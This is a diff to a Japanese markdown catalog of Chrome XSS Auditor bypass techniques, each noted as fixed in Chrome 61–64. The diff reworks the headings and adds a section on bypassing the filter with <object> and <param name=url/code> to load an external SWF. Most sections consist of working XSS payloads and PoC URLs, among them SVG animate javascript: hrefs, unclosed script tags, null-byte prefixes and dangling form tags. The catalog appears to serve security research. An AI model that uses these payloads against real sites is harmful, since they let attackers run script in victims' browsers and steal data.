@@ -24,7 +24,7 @@ https://vulnerabledoma.in/bypass/text?q=%3Csvg%3E%3Canimate+xlink%3Ahref%3D%23x+
 ```html
 <svg><animate xlink:href=#x attributeName=href values=&#106;avascript:alert(1) /><a id=x><rect width=100 height=100 /></a>
 ```
-### 半端なscriptタグの閉じタグの利用(Chromeのみ)
+## 半端なscriptタグの閉じタグの利用(Chromeのみ)
 補足:
 
 Chrome 61で修正。
@@ -42,7 +42,7 @@ https://vulnerabledoma.in/bypass/text?type=4&q=%3Cscript%3Ealert(1)%3C/script
 ```html
 <div> <script>alert(1)</script </div><div id="x"></div>
 ```
-### 複数のnull文字の利用(Chrome)
+## 複数のnull文字の利用(Chrome)
 補足:
 
 Chrome 62で修正。
@@ -61,7 +61,7 @@ https://vulnerabledoma.in/bypass/text?q=%00%00%00%00%00%00%00%3Cscript%3Ealert(1
 ```html
 [0x00][0x00][0x00][0x00][0x00][0x00][0x00]<script>alert(1)</script>
 ```
-### scriptタグ内の`-->`によるコメントの利用(Chrome)
+## scriptタグ内の`-->`によるコメントの利用(Chrome)
 補足:
 
 Chrome 62で修正。
@@ -80,7 +80,7 @@ https://vulnerabledoma.in/bypass/text?type=9&q=%3Cscript%3Ealert(1)%0A--%3E
 <div><script>alert(1)
 --></div><script src=/test.js></script>
 ```
-### 半端なformタグの利用(情報の取得のみ)(Chrome)
+## 半端なformタグの利用(情報の取得のみ)(Chrome)
 補足:
 
 Chrome 62で修正。
@@ -108,6 +108,28 @@ PoC:
 <form action="form2">
 <input type="hidden" name="secret" value="a09d3ef0">
 </form>
+```
+## `<object>`と`<param name=url/code>`の利用(Chromeのみ)
+補足:
+
+Chrome 64で修正。
+
+攻撃可能条件:
+1. 任意のタグが書けるXSSがある
+2. ターゲットの環境でFlashが利用できる
+
+参考URL:
+* http://masatokinugawa.l0.cm/2016/12/xss12.html
+
+PoC:
+
+https://vulnerabledoma.in/bypass/text?q=%3Cobject%20allowscriptaccess=always%3E%3Cparam%20name=url%20value=https://l0.cm/xss.swf%3E
+```html
+<object allowscriptaccess=always><param name=url value=https://l0.cm/xss.swf>
+```
+https://vulnerabledoma.in/bypass/text?q=%3Cobject%20allowscriptaccess=always%3E%3Cparam%20name=code%20value=https://l0.cm/xss.swf%3E
+```html
+<object allowscriptaccess=always><param name=code value=https://l0.cm/xss.swf>
 ```
 # IE/EdgeのXSSフィルター
 WIP
